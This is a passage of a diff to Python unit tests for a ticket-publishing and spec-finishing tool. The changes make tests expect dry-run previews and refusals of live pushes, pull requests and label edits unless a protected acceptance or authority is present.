             ("no-title", "## Tickets\n\n" + ticket_block("T1")),
@@ -884,11 +1007,13 @@ class TestPlanLint(unittest.TestCase):
                 self.assertEqual(result["status"], "fail")
                 self.assertEqual(_codes(result["errors"]), [code])
                 self.assertEqual(result["warnings"], [])
+        blank = bong_tracker.lint_plan(plan_with(ticket_block("T1", verification="")))
+        self.assertEqual(_codes(blank["errors"]), ["invalid-contract", "missing-verification"])
 
     def test_error_entries_name_the_ticket_and_line(self) -> None:
-        text = plan_with(ticket_block("T1", touches="src/a.py src/b.py"))
+        text = plan_with(ticket_block("T1", touches="literal:src/a.py src/b.py"))
         result = bong_tracker.lint_plan(text)
-        touch_line = text.splitlines().index("- Touches: src/a.py src/b.py") + 1
+        touch_line = text.splitlines().index("- Touches: literal:src/a.py src/b.py") + 1
         self.assertEqual(
             result["errors"],
             [
@@ -896,7 +1021,7 @@ class TestPlanLint(unittest.TestCase):
                     "ticket": "T1",
                     "line": touch_line,
                     "code": "touches-spaces",
-                    "message": "Touches entry 'src/a.py src/b.py' contains spaces; separate Touches entries with commas",
+                    "message": "Touches entry 'literal:src/a.py src/b.py' contains spaces; separate Touches entries with commas",
                 }
             ],
         )
@@ -968,21 +1093,19 @@ class TestPlanLint(unittest.TestCase):
         self.assertEqual(result, {"status": "ok", "tickets": 2, "errors": [], "warnings": []})
 
     def test_touches_spaces_is_reported_for_a_ticket_that_is_not_ready(self) -> None:
-        text = plan_with(ticket_block("T1", labels="ticket, needs-human", touches="src/a.py src/b.py"))
+        text = plan_with(ticket_block("T1", labels="ticket, needs-human", touches="literal:src/a.py src/b.py"))
         self.assertEqual(_codes(bong_tracker.lint_plan(text)["errors"]), ["touches-spaces"])
 
     def test_warnings_are_reported_and_keep_the_status_ok(self) -> None:
-        cases = [
-            ("missing-ticket-label", plan_with(ticket_block("T1", labels="ready-for-agent"))),
-            ("broad-touches", plan_with(ticket_block("T1", touches="**"))),
-            ("broad-touches", plan_with(ticket_block("T1", touches="."))),
-        ]
-        for code, text in cases:
-            with self.subTest(code=code, text=text[:60]):
-                result = bong_tracker.lint_plan(text)
-                self.assertEqual(result["status"], "ok")
-                self.assertEqual(result["errors"], [])
-                self.assertEqual(_codes(result["warnings"]), [code])
+        result = bong_tracker.lint_plan(plan_with(ticket_block("T1", labels="ready-for-agent")))
+        self.assertEqual(result["status"], "ok")
+        self.assertEqual(_codes(result["warnings"]), ["missing-ticket-label"])
+        for selector in ("**", "."):
+            with self.subTest(selector=selector):
+                result = bong_tracker.lint_plan(plan_with(ticket_block("T1", touches=selector)))
+                self.assertEqual(result["status"], "fail")
+                self.assertEqual(_codes(result["errors"]), ["invalid-contract"])
+                self.assertEqual(_codes(result["warnings"]), ["broad-touches"])
 
     def test_fenced_title_and_parent_marker_are_ignored(self) -> None:
         text = (
@@ -999,7 +1122,7 @@ class TestPlanLint(unittest.TestCase):
             "### Ticket T1: Title T1\n"
             "- Labels: ticket, ready-for-agent\n"
             "- Blocked by: none\n"
-            "- Touches: src/a.py\n"
+            "- Touches: literal:src/a.py\n"
             "- Verification: pytest tests/test_a.py\n\n"
             "**Scope**\n"
             "- Example of a plan entry:\n"
@@ -1010,20 +1133,20 @@ class TestPlanLint(unittest.TestCase):
             "```\n\n"
             "**Out of Scope**\n- Unrelated changes\n\n"
             "**Acceptance Criteria**\n"
-            "- [ ] Works\n"
+            "- [ ] AC-1: Works\n"
         )
         self.assertEqual(bong_tracker.lint_plan(text), {"status": "ok", "tickets": 1, "errors": [], "warnings": []})
         ticket = bong_tracker.parse_plan_markdown(text)["tickets"][0]
-        self.assertEqual(ticket["touches"], ["src/a.py"])
+        self.assertEqual(ticket["touches"], ["literal:src/a.py"])
         self.assertIsNone(ticket["issue_number"])
         body = bong_tracker.format_ticket_issue_body(ticket, 1, [])
         self.assertEqual(
             body,
-            "Parent: #1\nBlocked by: none\nTouches: src/a.py\n\n- Verification: pytest tests/test_a.py\n\n"
+            "Parent: #1\nBlocked by: none\nTouches: literal:src/a.py\n\n- Verification: pytest tests/test_a.py\n\n"
             "**Scope**\n- Example of a plan entry:\n```markdown\n### Ticket T9: Example\n"
             "- Touches: example/only.py\n<!-- bong-issue: #9 -->\n```\n\n"
             "**Out of Scope**\n- Unrelated changes\n\n"
-            "**Acceptance Criteria**\n- [ ] Works\n",
+            "**Acceptance Criteria**\n- [ ] AC-1: Works\n",
         )
 
     def test_two_ticket_blocker_cycle_is_reported_once_and_names_both(self) -> None:
@@ -1094,9 +1217,12 @@ class TestPublishLint(unittest.TestCase):
                     self.assertEqual(result.exit_code, 1, result.stderr)
                     self.assertEqual(fake.calls, [])
                     self.assertEqual(path.read_text(encoding="utf-8"), plan)
-                out = json.loads(result.stdout)
-                self.assertEqual(out["status"], "fail")
-                self.assertEqual(_codes(out["errors"]), ["missing-touches"])
+                if extra:
+                    out = json.loads(result.stdout)
+                    self.assertEqual(out["status"], "fail")
+                    self.assertIn("missing-touches", _codes(out["errors"]))
+                else:
+                    self.assertIn("trusted authority", json.loads(result.stderr)["error"])
 
     def test_duplicate_id_stops_publish_with_duplicate_message_not_cycle(self) -> None:
         plan = plan_with(
@@ -1111,25 +1237,25 @@ class TestPublishLint(unittest.TestCase):
             fake = FakeTracker()
             with mock.patch.object(bong_tracker, "run_cmd", new=fake):
                 with self.assertRaises(bong_tracker.PlanLintError) as ctx:
-                    bong_tracker.publish_plan(path, tracker_config("gitea"), root)
+                    bong_tracker.publish_plan(path, tracker_config("gitea"), root, dry_run=True)
             self.assertEqual(fake.calls, [])
             self.assertEqual(_codes(ctx.exception.result["errors"]), ["duplicate-id"])
             fake_cli = FakeTracker()
-            result = run_tracker(tracker_config("gitea"), fake_cli, ["publish-plan", str(path)])
+            result = run_tracker(tracker_config("gitea"), fake_cli, ["publish-plan", str(path), "--dry-run"])
         self.assertEqual(result.exit_code, 1)
         self.assertEqual(fake_cli.calls, [])
         self.assertIn("duplicate ticket id T1", json.loads(result.stdout)["errors"][0]["message"])
         self.assertNotIn("cycle", result.stdout + result.stderr)
 
-    def test_no_lint_flag_lets_a_plan_with_lint_errors_publish(self) -> None:
+    def test_no_lint_flag_only_previews_a_plan_with_lint_errors(self) -> None:
         with tempfile.TemporaryDirectory() as tmp:
             path = Path(tmp) / "plan.md"
             path.write_text(plan_with(ticket_block("T1", touches=None)), encoding="utf-8")
             fake = FakeTracker()
-            result = run_tracker(tracker_config("gitea"), fake, ["publish-plan", str(path), "--no-lint"])
+            result = run_tracker(tracker_config("gitea"), fake, ["publish-plan", str(path), "--no-lint", "--dry-run"])
         self.assertEqual(result.exit_code, 0, result.stderr)
-        self.assertEqual(_create_count(fake), 2)
-        self.assertEqual([t["status"] for t in json.loads(result.stdout)["tickets"]], ["created"])
+        self.assertEqual(_create_count(fake), 0)
+        self.assertEqual([t["status"] for t in json.loads(result.stdout)["tickets"]], ["dry-run"])
 
     def test_blocker_cycle_stops_publish_before_any_command(self) -> None:
         plan = plan_with(ticket_block("T1", blocked_by="T2"), ticket_block("T2", blocked_by="T1"))
@@ -1137,7 +1263,7 @@ class TestPublishLint(unittest.TestCase):
             path = Path(tmp) / "plan.md"
             path.write_text(plan, encoding="utf-8")
             fake = FakeTracker()
-            result = run_tracker(tracker_config("gitea"), fake, ["publish-plan", str(path)])
+            result = run_tracker(tracker_config("gitea"), fake, ["publish-plan", str(path), "--dry-run"])
         self.assertEqual(result.exit_code, 1, result.stderr)
         self.assertEqual(fake.calls, [])
         self.assertEqual(_codes(json.loads(result.stdout)["errors"]), ["blocker-cycle"])
@@ -1319,77 +1445,30 @@ class TestBuildPrCreateCmd(unittest.TestCase):
 
 
 class TestFinishSpec(unittest.TestCase):
-    def test_real_final_checks_include_committed_and_external_commands(self) -> None:
+    def test_committed_and_external_checks_are_read_but_cannot_run_unprotected(self) -> None:
         import bong_worktree
         repo = self._repo()
-        committed = repo / ".bong" / "config.json"
-        cfg = json.loads(committed.read_text())
-        cfg["checks"] = {"old": "true", "new": "false"}
-        committed.write_text(json.dumps(cfg))
+        path = repo / ".bong/config.json"
+        committed = json.loads(path.read_text())
+        committed["checks"] = {"committed": "echo committed"}
+        path.write_text(json.dumps(committed))
         _git(repo, "add", "-f", ".bong/config.json")
-        _git(repo, "commit", "-q", "-m", "change checks")
-        external = repo.parent / (repo.name + "-override.json")
-        self.addCleanup(external.unlink, missing_ok=True)
-        cfg = tracker_config("github")
-        cfg["checks"] = {"old": "true"}
-        external.write_text(json.dumps(cfg))
-        with mock.patch.object(bong_worktree, "_ensure_spec_worktree", return_value=repo):
-            record = bong_worktree.run_checks(1, None, repo, config_path=str(external), spec=True, extra_cmds=["true"])
-        self.assertEqual(record["status"], "fail")
-        self.assertIn("false", [r["cmd"] for r in record["results"]])
+        _git(repo, "commit", "-qm", "configure checks")
+        head = _rev(repo, "HEAD")
+        self.assertIn(("committed", "echo committed"), bong_worktree._committed_check_entries(repo, head, ".bong/config.json"))
+        self.assertIn(("external", "echo external"), bong_worktree._check_entries({"checks": {"external": "echo external"}}))
+        with self.assertRaisesRegex(RuntimeError, "protected authority"):
+            bong_worktree.run_checks(1, None, repo, spec=True)
+
+    def test_legacy_publication_approval_does_not_authorize_live_finish(self) -> None:
+        repo = self._repo()
+        decision = self._open_publish(repo)
+        bong_flow.decision_answer(repo, bong_common.DEFAULT_STATE_PATH, 1, "publish", decision["revision"], decision["id"], "approve")
         fake = FinishFake(CLOSED_CHILDREN, PARENT_VIEWS)
-        with mock.patch.object(bong_tracker, "run_cmd", new=fake):
-            result = bong_tracker.finish_spec(cfg, repo, 1, no_approval=True, config_path=str(external))
-        self.assertEqual(result["status"], "refused")
+        out = self._finish(fake, repo=repo, approval=decision["revision"])
+        self.assertEqual(out["status"], "refused")
+        self.assertIn("protected exact-build acceptance", out["reason"])
         self.assertEqual(_writes(fake.calls), [])
-        committed_cfg = json.loads(committed.read_text())
-        committed_cfg["checks"] = {"replacement": "true"}
-        committed.write_text(json.dumps(committed_cfg))
-        _git(repo, "add", "-f", ".bong/config.json")
-        _git(repo, "commit", "-q", "-m", "replace checks")
-        with mock.patch.object(bong_worktree, "_ensure_spec_worktree", return_value=repo):
-            record = bong_worktree.run_checks(1, None, repo, config_path=str(external), spec=True, extra_cmds=["true"])
-        self.assertEqual(record["status"], "pass")
-        views = {1: {**PARENT_VIEWS[1], "body": "## End-to-End Verification\ntrue"}}
-        fake = FinishFake(CLOSED_CHILDREN, views)
-        with mock.patch.object(bong_tracker, "run_cmd", new=fake):
-            result = bong_tracker.finish_spec(cfg, repo, 1, dry_run=True, config_path=str(external))
-        self.assertEqual(result["status"], "dry-run")
-
-    def test_guarded_spec_checks_feed_approved_publication_with_both_configs(self) -> None:
-        import bong_flow
-        import bong_worktree
-
-        repo = self._repo()
-        committed = repo / ".bong/config.json"
-        cfg = json.loads(committed.read_text())
-        cfg["checks"] = {"committed": "echo committed", "e2e": "true"}
-        committed.write_text(json.dumps(cfg))
-        _git(repo, "add", "-f", ".bong/config.json")
-        _git(repo, "commit", "-q", "-m", "configure test checks")
-        cfg = tracker_config("github")
-        cfg["checks"] = {"local": "echo local"}
-        external = repo.parent / (repo.name + "-override.json")
-        self.addCleanup(external.unlink, missing_ok=True)
-        external.write_text(json.dumps(cfg))
-        state_path = bong_flow.DEFAULT_STATE_PATH
-        fake = FinishFake(CLOSED_CHILDREN, {1: {**PARENT_VIEWS[1], "body": "## End-to-End Verification\ntrue"}})
-        with mock.patch.object(bong_tracker, "run_cmd", new=fake), mock.patch.object(
-            bong_worktree, "_ensure_spec_worktree", return_value=repo
-        ):
-            decision = bong_flow.spec_checks(cfg, repo, 1, str(external), state_path)["decision"]
-            opened = bong_flow.decision_open(repo, state_path, 1, **decision)["decision"]
-            bong_flow.decision_answer(repo, state_path, 1, decision["key"], decision["revision"], opened["id"], "approve")
-            evidence = bong_flow.spec_checks(cfg, repo, 1, str(external), state_path)
-            self.assertEqual([row["cmd"] for row in evidence["results"]], ["echo local", "echo committed", "true"])
-            preview = bong_tracker.finish_spec(cfg, repo, 1, dry_run=True, config_path=str(external))
-            self.assertEqual(_writes(fake.calls), [])
-            public = preview["approval"]
-            opened = bong_flow.decision_open(repo, state_path, 1, public["key"], public["revision"], public["question"])["decision"]
-            bong_flow.decision_answer(repo, state_path, 1, public["key"], public["revision"], opened["id"], "approve")
-            result = bong_tracker.finish_spec(cfg, repo, 1, approval=public["revision"], config_path=str(external))
-        self.assertEqual(result["head_sha"], evidence["head_sha"])
-        self.assertEqual(_writes(fake.calls)[0], pinned_push(evidence["head_sha"]))
 
     def test_committed_config_must_exist_and_be_valid(self) -> None:
         import bong_worktree
@@ -1407,7 +1486,7 @@ class TestFinishSpec(unittest.TestCase):
         with self.assertRaisesRegex(ValueError, "missing from spec commit"):
             bong_worktree._committed_check_entries(repo, head, ".bong/config.json")
 
-    def test_final_checks_allow_a_never_tracked_local_config(self) -> None:
+    def test_untracked_local_config_does_not_authorize_checks(self) -> None:
         import bong_worktree
         with tempfile.TemporaryDirectory() as tmp:
             repo = Path(tmp)
@@ -1417,10 +1496,9 @@ class TestFinishSpec(unittest.TestCase):
             _git(repo, "commit", "-q", "-m", "initial")
             (repo / ".bong").mkdir()
             (repo / ".bong/config.json").write_text(json.dumps({"checks": {"test": "true"}}))
-            with mock.patch.object(bong_worktree, "_ensure_spec_worktree", return_value=repo):
-                record = bong_worktree.run_checks(1, None, repo, spec=True)
-            self.assertEqual(record["status"], "pass")
-            self.assertEqual([r["cmd"] for r in record["results"]], ["true"])
+            self.assertEqual(bong_worktree._committed_check_entries(repo, _rev(repo, "HEAD"), ".bong/config.json"), [])
+            with self.assertRaisesRegex(RuntimeError, "protected authority"):
+                bong_worktree.run_checks(1, None, repo, spec=True)
 
     def test_publication_manifest_blocks_missing_duplicate_and_foreign_children(self) -> None:
         key = "a" * 32
@@ -1436,15 +1514,16 @@ class TestFinishSpec(unittest.TestCase):
         self.assertFalse(bong_tracker._publication_problem({"body": "legacy"}, []))
         self.assertTrue(bong_tracker._publication_problem({"body": ""}, []))
 
-    def test_identity_only_parent_manifest_can_be_restored_by_ticket_edit(self) -> None:
+    def test_identity_only_parent_manifest_requires_protected_reconciliation(self) -> None:
         key = "a" * 32
         marker = f"<!-- bong-publication: {key}:parent -->"
         parent = {"number": 1, "title": "Spec", "body": marker + "\n\nSpec"}
         fake = FakeTracker(views={1: parent})
         body = marker + '\n<!-- bong-expected-tickets: ["T1","T2"] -->\n\nSpec'
         with mock.patch.object(bong_tracker, "run_cmd", new=fake):
-            result = bong_tracker.ticket_edit(tracker_config("gitea"), Path("."), "1", body_text=body)
-        self.assertTrue(result["edited"])
+            with self.assertRaises(RuntimeError):
+                bong_tracker.ticket_edit(tracker_config("gitea"), Path("."), "1", body_text=body)
+        self.assertEqual(fake.calls, [])
         restored = {"body": body}
         children = [{"body": f"<!-- bong-publication: {key}:{tid} -->"} for tid in ("T1", "T2")]
         self.assertFalse(bong_tracker._publication_problem(restored, children))
@@ -1454,17 +1533,17 @@ class TestFinishSpec(unittest.TestCase):
         path = repo / ".bong" / "handoffs" / "spec-1-checks.json"
         valid = json.loads(path.read_text())
         path.unlink()
-        self.assertEqual(self._finish(FinishFake(CLOSED_CHILDREN, PARENT_VIEWS), repo=repo, no_approval=True)["status"], "refused")
+        self.assertEqual(self._finish(FinishFake(CLOSED_CHILDREN, PARENT_VIEWS), repo=repo, dry_run=True)["status"], "refused")
         for change in ({"kind": "wave"}, {"head_sha": "stale"}, {"dirty": True},
                        {"results": []}, {"results": None}, {"results": [{"cmd": "pytest", "exit": 1}]}):
             with self.subTest(change=change):
                 path.write_text(json.dumps({**valid, **change}))
                 fake = FinishFake(CLOSED_CHILDREN, PARENT_VIEWS)
-                self.assertEqual(self._finish(fake, repo=repo, no_approval=True)["status"], "refused")
+                self.assertEqual(self._finish(fake, repo=repo, dry_run=True)["status"], "refused")
                 self.assertEqual(_writes(fake.calls), [])
         path.write_text(json.dumps(valid))
         (repo / "dirty.txt").write_text("dirty")
-        self.assertEqual(self._finish(FinishFake(CLOSED_CHILDREN, PARENT_VIEWS), repo=repo, no_approval=True)["status"], "refused")
+        self.assertEqual(self._finish(FinishFake(CLOSED_CHILDREN, PARENT_VIEWS), repo=repo, dry_run=True)["status"], "refused")
 
     def test_final_checks_must_include_every_configured_command(self) -> None:
         repo = self._repo()
@@ -1472,7 +1551,7 @@ class TestFinishSpec(unittest.TestCase):
         config["checks"] = {"unit": "pytest", "e2e": "npm test"}
         fake = FinishFake(CLOSED_CHILDREN, PARENT_VIEWS)
         with mock.patch.object(bong_tracker, "run_cmd", new=fake):
-            self.assertEqual(bong_tracker.finish_spec(config, repo, 1, no_approval=True)["status"], "refused")
+            self.assertEqual(bong_tracker.finish_spec(config, repo, 1, dry_run=True)["status"], "refused")
         self.assertEqual(_writes(fake.calls), [])
 
     def _repo(self, ahead: int = 1) -> Path:
@@ -1516,7 +1595,7 @@ class TestFinishSpec(unittest.TestCase):
         _git(repo, "remote", "set-url", "--add", "--push", "origin", "https://github.com/Bongbetic/other.git")
         fake = FinishFake(CLOSED_CHILDREN, PARENT_VIEWS)
         with self.assertRaisesRegex(RuntimeError, "origin push URLs"):
-            self._finish(fake, repo=repo)
+            self._finish(fake, repo=repo, dry_run=True)
         self.assertEqual(_writes(fake.calls), [])
 
     def test_finish_spec_allows_equivalent_ssh_push_destination(self) -> None:
@@ -1570,14 +1649,14 @@ class TestFinishSpec(unittest.TestCase):
             ],
         )
 
-    def test_open_child_refuses_for_real_and_dry_run_and_pushes_nothing(self) -> None:
+    def test_open_child_prevents_preview_and_live_finish_is_held(self) -> None:
         issues = make_spec([make_issue(2, READY, "src/a/**"), make_issue(3, ["ticket"], "src/b/**", state="CLOSED")])
-        for dry_run in (False, True):
-            with self.subTest(dry_run=dry_run):
-                fake = FinishFake(issues, PARENT_VIEWS)
-                result = self._finish(fake, dry_run=dry_run)
-                self.assertEqual(result, {"status": "refused", "open_children": [2]})
-                self.assertEqual(_writes(fake.calls), [])
+        fake = FinishFake(issues, PARENT_VIEWS)
+        self.assertEqual(self._finish(fake, dry_run=True), {"status": "refused", "open_children": [2]})
+        live = self._finish(fake)
+        self.assertEqual(live["status"], "refused")
+        self.assertIn("protected exact-build acceptance", live["reason"])
+        self.assertEqual(_writes(fake.calls), [])
 
     def _open_publish(self, repo: Path, state: str = bong_common.DEFAULT_STATE_PATH) -> dict:
         fake = FinishFake(CLOSED_CHILDREN, PARENT_VIEWS)
@@ -1598,13 +1677,13 @@ class TestFinishSpec(unittest.TestCase):
         self.assertEqual(self._finish(fake, repo=repo, approval=revision)["status"], "refused")
         self.assertEqual(_writes(fake.calls), [])
 
-    def test_malformed_publication_state_fails_closed(self) -> None:
+    def test_legacy_state_cannot_enable_live_finish(self) -> None:
         repo = self._repo()
         state = ".bong/custom-state.json"
         (repo / state).write_text("[]", encoding="utf-8")
         fake = FinishFake(CLOSED_CHILDREN, PARENT_VIEWS)
-        with self.assertRaisesRegex(ValueError, "decision state must be a JSON object"):
-            self._finish(fake, repo=repo, state_path=state)
+        result = self._finish(fake, repo=repo, state_path=state)
+        self.assertEqual(result["status"], "refused")
         self.assertEqual(_writes(fake.calls), [])
 
     def test_approved_operation_inputs_and_head_cannot_change(self) -> None:
@@ -1638,61 +1717,29 @@ class TestFinishSpec(unittest.TestCase):
         self.assertEqual(self._finish(fake, repo=repo, state_path=state)["status"], "refused")
         self.assertEqual(_writes(fake.calls), [])
 
-    def test_approved_push_pins_the_commit_even_if_local_branch_moves(self) -> None:
+    def test_preview_pins_the_current_spec_head_without_pushing(self) -> None:
         repo = self._repo()
-        remote = repo.parent / f"{repo.name}-remote.git"
-        self.addCleanup(shutil.rmtree, remote, ignore_errors=True)
-        _git(repo, "init", "--bare", str(remote))
-        head = REAL_RUN_CMD(["git", "rev-parse", "HEAD"], cwd=repo).stdout.strip()
-        decision = self._open_publish(repo)
-        revision = decision["revision"]
-        bong_flow.decision_answer(
-            repo, bong_common.DEFAULT_STATE_PATH, 1, "publish", revision, decision["id"], "approve",
-        )
-        _git(repo, "remote", "set-url", "origin", str(remote))
         fake = FinishFake(CLOSED_CHILDREN, PARENT_VIEWS)
+        head = _rev(repo, "bong/spec-1")
+        preview = self._finish(fake, repo=repo, dry_run=True)
+        self.assertEqual(preview["commands"][0], pinned_push(head))
+        self.assertEqual(_writes(fake.calls), [])
 
-        def run(cmd, cwd=None, input_text=None, check=True):
-            if cmd[:3] == ["git", "remote", "get-url"]:
-                return _done(cmd, REMOTE_URL + "\n")
-            if cmd[:2] == ["git", "push"]:
-                _git(repo, "commit", "--allow-empty", "-m", "moved during publication")
-                return REAL_RUN_CMD(cmd, cwd=cwd, check=check)
-            return fake(cmd, cwd=cwd, input_text=input_text, check=check)
-
-        with mock.patch.object(bong_tracker, "run_cmd", new=run):
-            # Even with an approved decision in state, omitting --approval must refuse with no writes.
-            refused = bong_tracker.finish_spec(tracker_config("github"), repo, 1)
-            self.assertEqual(refused["status"], "refused")
-            self.assertEqual(_writes(fake.calls), [])
-            result = bong_tracker.finish_spec(tracker_config("github"), repo, 1, approval=revision)
-        self.assertEqual(result["status"], "ok")
-        self.assertEqual(REAL_RUN_CMD(["git", "rev-parse", "refs/heads/bong/spec-1"], cwd=remote).stdout.strip(), head)
-        self.assertEqual(REAL_RUN_CMD(["git", "rev-parse", "@{upstream}"], cwd=repo).stdout.strip(), head)
-        self.assertNotEqual(REAL_RUN_CMD(["git", "rev-parse", "HEAD"], cwd=repo).stdout.strip(), head)
-
-    def test_bare_finish_spec_refuses_without_approval_and_rejects_conflicting_flags(self) -> None:
+    def test_live_finish_requires_protected_acceptance_and_preview_rejects_conflicting_flags(self) -> None:
         repo = self._repo()
         fake = FinishFake(CLOSED_CHILDREN, PARENT_VIEWS)
         result = self._finish(fake, repo=repo)
         self.assertEqual(result["status"], "refused")
-        self.assertIn("--no-approval", result["reason"])
+        self.assertIn("protected exact-build acceptance", result["reason"])
         self.assertEqual(_writes(fake.calls), [])
-
         with self.assertRaisesRegex(ValueError, "Cannot combine --approval with --no-approval"):
-            self._finish(fake, repo=repo, approval="abc", no_approval=True)
-        with mock.patch.object(bong_tracker, "find_repo_root", return_value=repo):
-            cli_bare = run_tracker(tracker_config("github"), fake, ["finish-spec", "1"])
-        self.assertEqual(cli_bare.exit_code, 1)
-        self.assertEqual(json.loads(cli_bare.stdout)["status"], "refused")
-        self.assertEqual(_writes(fake.calls), [])
-
+            self._finish(fake, repo=repo, dry_run=True, approval="abc", no_approval=True)
         cli_conflict = run_cli(bong_tracker, ["finish-spec", "1", "--approval", "abc", "--no-approval"])
         self.assertEqual(cli_conflict.exit_code, 2)
 
     def test_spec_branch_with_no_commits_ahead_is_refused(self) -> None:
         fake = FinishFake(CLOSED_CHILDREN, PARENT_VIEWS)
-        result = self._finish(fake, ahead=0)
+        result = self._finish(fake, ahead=0, dry_run=True)
         self.assertEqual(result, {"status": "refused", "reason": "spec branch has no commits ahead of main"})
         self.assertEqual(_writes(fake.calls), [])
 
@@ -1701,7 +1748,7 @@ class TestFinishSpec(unittest.TestCase):
         self.addCleanup(shutil.rmtree, repo, ignore_errors=True)
         fake = FinishFake(CLOSED_CHILDREN, PARENT_VIEWS)
         with self.assertRaisesRegex(RuntimeError, "bong/spec-1 not found"):
-            self._finish(fake, repo=repo)
+            self._finish(fake, repo=repo, dry_run=True)
         self.assertEqual(_writes(fake.calls), [])
 
     def test_missing_base_branch_is_an_error(self) -> None:
@@ -1709,142 +1756,69 @@ class TestFinishSpec(unittest.TestCase):
         _git(repo, "branch", "-m", "main", "trunk")
         fake = FinishFake(CLOSED_CHILDREN, PARENT_VIEWS)
         with self.assertRaisesRegex(RuntimeError, "Base branch 'main' not found"):
-            self._finish(fake, repo=repo)
+            self._finish(fake, repo=repo, dry_run=True)
         self.assertEqual(_writes(fake.calls), [])
 
     def test_config_without_remote_branch_names_the_key(self) -> None:
         config = tracker_config("github")
         del config["remote"]["branch"]
         with self.assertRaisesRegex(ValueError, "remote.branch"):
-            bong_tracker.finish_spec(config, self._repo(1), "1")
+            bong_tracker.finish_spec(config, self._repo(1), "1", dry_run=True)
 
-    def test_failed_push_stops_before_pull_request_and_label(self) -> None:
-        repo = self._repo()
-        head = _rev(repo, "bong/spec-1")
+    def test_live_finish_never_attempts_an_unmanaged_push(self) -> None:
         fake = FinishFake(CLOSED_CHILDREN, PARENT_VIEWS, push_fails=True)
-        with self.assertRaisesRegex(RuntimeError, "git push"):
-            self._finish(fake, repo=repo, no_approval=True)
-        self.assertEqual(_writes(fake.calls), [pinned_push(head)])
+        self.assertEqual(self._finish(fake, no_approval=True)["status"], "refused")
+        self.assertEqual(_writes(fake.calls), [])
         self.assertEqual(fake.bodies, [])
 
-    def test_happy_path_pushes_creates_labels_then_comments(self) -> None:
-        repo = self._repo()
-        head = _rev(repo, "bong/spec-1")
+    def test_legacy_bypass_cannot_push_create_label_or_comment(self) -> None:
         fake = FinishFake(CLOSED_CHILDREN, PARENT_VIEWS)
-        result = self._finish(fake, repo=repo, no_approval=True)
-        self.assertEqual(
-            result,
-            {
-                "status": "ok",
-                "parent": "1",
-                "branch": "bong/spec-1",
-                "base": "main",
-                "pushed": True,
-                "head_sha": head,
-                "pr": PR_URL,
-                "label": "awaiting-merge",
-                "comment": "posted",
-            },
-        )
-        writes = _writes(fake.calls)
-        self.assertEqual(len(writes), 4)
-        body_path = _flag(writes[1], "--body-file")
-        self.assertEqual(
-            writes,
-            [
-                pinned_push(head),
-                ["gh", "pr", "create", "--base", "main", "--head", "bong/spec-1", "--title", "Auth spec", "--body-file", body_path, "-R", "Bongbetic/demo"],
-                ["gh", "issue", "edit", "1", "--add-label", "awaiting-merge", "-R", "Bongbetic/demo"],
-                ["gh", "issue", "comment", "1", "--body-file", "-", "-R", "Bongbetic/demo"],
-            ],
-        )
-        self.assertEqual(fake.bodies, ["Closes #1\n\n- #2 Ticket 2\n- #3 Ticket 3\n"])
-        self.assertFalse(Path(body_path).exists())
-        self.assertEqual(
-            fake.comments,
-            [f"Spec branch bong/spec-1 pushed; pull request {PR_URL} waits for a person to merge."],
-        )
-
-    def test_already_existing_pull_request_counts_as_success(self) -> None:
-        for message in ('a pull request already exists for "bong/spec-1"', "Pull request ALREADY EXISTS"):
-            with self.subTest(message=message):
-                fake = FinishFake(CLOSED_CHILDREN, PARENT_VIEWS, create_rc=1, create_stdout="", create_stderr=message)
-                result = self._finish(fake, no_approval=True)
-                self.assertEqual(result["status"], "ok")
-                self.assertEqual(result["pr"], "exists")
-                self.assertIn(["gh", "issue", "edit", "1", "--add-label", "awaiting-merge", "-R", "Bongbetic/demo"], fake.calls)
-                self.assertEqual(result["comment"], "skipped")
-                self.assertEqual(fake.comments, [])
-
-    def test_other_create_failure_stops_before_label_and_comment(self) -> None:
-        fake = FinishFake(CLOSED_CHILDREN, PARENT_VIEWS, create_rc=1, create_stdout="", create_stderr="HTTP 422: no commits")
-        with self.assertRaisesRegex(RuntimeError, "HTTP 422"):
-            self._finish(fake, no_approval=True)
-        self.assertEqual([cmd[1:3] for cmd in _writes(fake.calls)], [["push", "--no-follow-tags"], ["pr", "create"]])
+        self.assertEqual(self._finish(fake, no_approval=True)["status"], "refused")
+        self.assertEqual(_writes(fake.calls), [])
         self.assertEqual(fake.comments, [])
 
-    def test_create_that_prints_no_url_reports_created(self) -> None:
-        fake = FinishFake(CLOSED_CHILDREN, PARENT_VIEWS, create_stdout="")
-        result = self._finish(fake, no_approval=True)
-        self.assertEqual(result["pr"], "created")
-        self.assertEqual(fake.comments, ["Spec branch bong/spec-1 pushed; its pull request waits for a person to merge."])
+    def test_existing_pull_request_does_not_authorize_unmanaged_finish(self) -> None:
+        for message in ('a pull request already exists for "bong/spec-1"', "Pull request ALREADY EXISTS"):
+            with self.subTest(message=message):
+                fake = FinishFake(CLOSED_CHILDREN, PARENT_VIEWS, create_rc=1, create_stderr=message)
+                self.assertEqual(self._finish(fake, no_approval=True)["status"], "refused")
+                self.assertEqual(_writes(fake.calls), [])
+
+    def test_live_finish_does_not_attempt_unmanaged_proposal_creation(self) -> None:
+        fake = FinishFake(CLOSED_CHILDREN, PARENT_VIEWS, create_rc=1, create_stderr="HTTP 422")
+        self.assertEqual(self._finish(fake, no_approval=True)["status"], "refused")
+        self.assertEqual(_writes(fake.calls), [])
+        self.assertEqual(fake.comments, [])
+
+    def test_empty_create_output_does_not_identify_a_url(self) -> None:
+        self.assertEqual(bong_tracker._last_url(""), "")
 
     def test_last_url_line_of_create_output_is_the_pull_request(self) -> None:
-        fake = FinishFake(
-            CLOSED_CHILDREN,
-            PARENT_VIEWS,
-            create_stdout="https://old.example.test/pulls/1\nCreating pull request\nhttps://git.example.test/pulls/9\n",
-        )
-        self.assertEqual(self._finish(fake, no_approval=True)["pr"], "https://git.example.test/pulls/9")
+        output = "https://old.example.test/pulls/1\nCreating pull request\nhttps://git.example.test/pulls/9\n"
+        self.assertEqual(bong_tracker._last_url(output), "https://git.example.test/pulls/9")
 
-    def test_no_pr_pushes_and_labels_but_opens_no_pull_request(self) -> None:
-        repo = self._repo()
-        head = _rev(repo, "bong/spec-1")
+    def test_no_pr_bypass_still_cannot_push_or_edit_labels(self) -> None:
         fake = FinishFake(CLOSED_CHILDREN, PARENT_VIEWS)
-        result = self._finish(fake, repo=repo, no_pr=True, no_approval=True)
-        self.assertEqual(
-            result,
-            {
-                "status": "ok", "parent": "1", "branch": "bong/spec-1", "base": "main", "pushed": True,
-                "head_sha": head, "pr": "skipped", "label": "awaiting-merge", "comment": "posted",
-            },
-        )
-        self.assertEqual(
-            _writes(fake.calls),
-            [
-                pinned_push(head),
